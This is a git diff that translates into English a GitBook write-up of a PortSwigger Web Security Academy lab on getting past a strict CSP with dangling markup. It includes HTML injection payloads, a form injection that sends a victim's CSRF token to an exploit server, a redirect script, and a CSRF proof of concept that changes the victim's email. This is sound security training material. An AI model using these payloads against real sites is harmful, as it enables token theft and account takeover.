@@ -1,29 +1,48 @@
 ---
+description: >-
+  Reflected XSS Protected by a Very Strict CSP Attack by Dangling Markup notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: code
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Reflected XSS Protected by a Very Strict CSP Attack by Dangling Markup
 
-# XSS réfléchi protégé par une CSP très stricte — attaque par balisage suspendu
-
-### Reflected XSS protected by very strict CSP, with dangling markup attack
+### Reflected XSS Protected by Very Strict CSP, with Dangling Markup Attack
 
 {% embed url="https://portswigger.net/web-security/cross-site-scripting/content-security-policy/lab-very-strict-csp-with-dangling-markup-attack" %}
 
-#### Objectif du labo
+#### Lab Objective
 
-* Réaliser une attaque XSS qui contourne la CSP et exfiltre le jeton CSRF d’un utilisateur simulé (via Burp Collaborator).
-* Utiliser ensuite ce jeton pour changer l’adresse e-mail de la victime en `hacker@evil-user.net`.
-* Le vecteur visible pour la victime doit contenir le mot **Click** (par ex. `Click me`) pour l’inciter à cliquer.
-* Compte de test : `wiener:peter`.
+* Conduct an XSS attack that bypasses the CSP and exfils the CSRF token of a simulated user (via Burp Collaborator).
+* Then use this token to change the victim's email address to `hacker@evil-user.net`.
+* The vector visible to the victim must contain the word **Click** (e.g. `Click me`) to encourage it to click.
+* Test account: `wiener:peter`.
 
-#### Observations initiales
+#### Observations Initiales
 
-* Dans le formulaire de mise à jour de l’e-mail, en ajoutant `?email=` dans l’URL on contrôle la valeur (`value`) de l’input `email`.
+* In the e-mail update form, adding `?email=` to the URL controls the value (`value`) of `email` input.
 
 <figure><img src="../../.gitbook/assets/image (389).png" alt=""><figcaption></figcaption></figure>
 
-Le champ est vulnérable à une injection de balises HTML (exemples d’essais) :
+The field is vulnerable to an injection of HTML tags (examples of testing):
 
-* `test"><h1>test</h1>` → le `<h1>` est injecté et rendu.
+* `test"><h1>test</h1>` → `<h1>` is injected and returned.
 
 ```html
 test"><h1>test</h1>
@@ -31,7 +50,7 @@ test"><h1>test</h1>
 
 <figure><img src="../../.gitbook/assets/image (390).png" alt="" width="422"><figcaption></figcaption></figure>
 
-* `test"><script>alert(0)</script>` → le `<script>` apparaît dans le formulaire mais **n’est pas exécuté**.
+* `test"><script>alert(0)</script>` → `<script>` appears in the form but ** is not executed**.
 
 ```javascript
 test"><script>alert(0)</script>
@@ -39,7 +58,7 @@ test"><script>alert(0)</script>
 
 <figure><img src="../../.gitbook/assets/image (391).png" alt="" width="429"><figcaption></figcaption></figure>
 
-La console navigateur indique un blocage lié à la politique de sécurité :
+The browser console indicates a security policy block:
 
 {% hint style="danger" %}
 Content-Security-Policy: The page’s settings blocked an inline script (script-src-elem) from being executed because it violates the following directive: “script-src 'self'”
@@ -47,18 +66,18 @@ Content-Security-Policy: The page’s settings blocked an inline script (script-
 
 <figure><img src="../../.gitbook/assets/image (392).png" alt=""><figcaption></figcaption></figure>
 
-En-tête CSP observé :
+Observed CSP header:
 
 `content-security-policy`\
 `default-src 'self';object-src 'none'; style-src 'self'; script-src 'self'; img-src 'self'; base-uri 'none';`
 
 <figure><img src="../../.gitbook/assets/image (393).png" alt=""><figcaption></figcaption></figure>
 
-#### Stratégie d’attaque (dangling markup)
+#### Attack Strategy (dangling Markup)
 
-* Plutôt que d’injecter un `<script>` (bloqué par la CSP), on ferme le formulaire courant et on **crée un nouveau formulaire** dont l’attribut `action` pointe vers notre serveur d’exploit (exploit server). Ce formulaire contient un bouton intitulé « Click me » pour inciter l’utilisateur à cliquer.
+* Instead of injecting a `<script>` (locked by the CSP), the current form is closed and a new form** is created with the `action` attribute pointing to our exploit server (exploit server). This form contains a button called "Click Me" to encourage the user to click.
 
-Exemple d’injection qui ferme le formulaire et en crée un nouveau (format URL-encodé dans la redirection) :
+Example of an injection that closes the form and creates a new one (URL-encoded format in the redirect):
 
 {% code overflow="wrap" %}
 ```javascript
@@ -68,13 +87,13 @@ test"></form><form class="login-form" name"change-email-form" action="https://ex
 
 <figure><img src="../../.gitbook/assets/image (394).png" alt=""><figcaption></figcaption></figure>
 
-* En ouvrant ce lien depuis la machine de la victime (par exemple via une redirection), si la victime clique sur le bouton, le CSRF token est envoyé dans l’URL vers le serveur d’exploit et apparaît dans les logs du serveur adverse.
+* By opening this link from the victim's machine (e.g. via redirect), if the victim clicks on the button, the CSRF token is sent in the URL to the exploit server and appears in the logs of the opposing server.
 
 <figure><img src="../../.gitbook/assets/image (395).png" alt=""><figcaption></figcaption></figure>
 
-#### Exemple de redirection injectée (pour forcer l’utilisateur vers la page vulnérable avec la charge utile)
+#### Example of Injected Redirection (to Force User to Vulnerable Page with Payload)
 
-* Script injecté côté attaquant pour rediriger la victime vers la page contenant la charge utile (URL encodée) :
+* Injected Script on the attacking side to redirect the victim to the payload page (encoded URL):
 
 ```javascript
 <script>
@@ -82,19 +101,19 @@ location="https://0a4100a704a163818169ee1c00f10037.web-security-academy.net/my-a
 </script>
 ```
 
-* Une fois la victime redirigée et le bouton cliqué, le token CSRF se retrouve dans les logs du serveur d’exploit.
+* Once the victim is redirected and the button clicked, the CSRF token is found in the logs of the exploit server.
 
 <figure><img src="../../.gitbook/assets/image (396).png" alt=""><figcaption></figcaption></figure>
 
-#### Exploitation post-exfiltration : utilisation du CSRF token pour changer l’e-mail
+#### Post-exfiltration Operation: Use of CSRF Token to Change Email
 
-* Après avoir obtenu le token CSRF (depuis les logs du serveur d’exploit), on construit une page HTML qui soumet un POST vers `/my-account/change-email` avec:
-  * `email = hacker@evil-user.net`
-  * `csrf = <token_obtenu>`
+* After obtaining the CSRF token (from the logs of the exploit server), an HTML page is built that submits a POST to `/my-account/change-email` with:
+* `email = hacker@evil-user.net`
+* `CSRF = <token_obtenu>`
 
 <figure><img src="../../.gitbook/assets/image (397).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Exemple de PoC HTML généré (par Burp ou manuellement) pour effectuer la requête POST automatisée
+Example of HTML PoC generated (by Burp or manually) to perform automated POST query
 
 <figure><img src="../../.gitbook/assets/image (398).png" alt=""><figcaption></figcaption></figure>
 
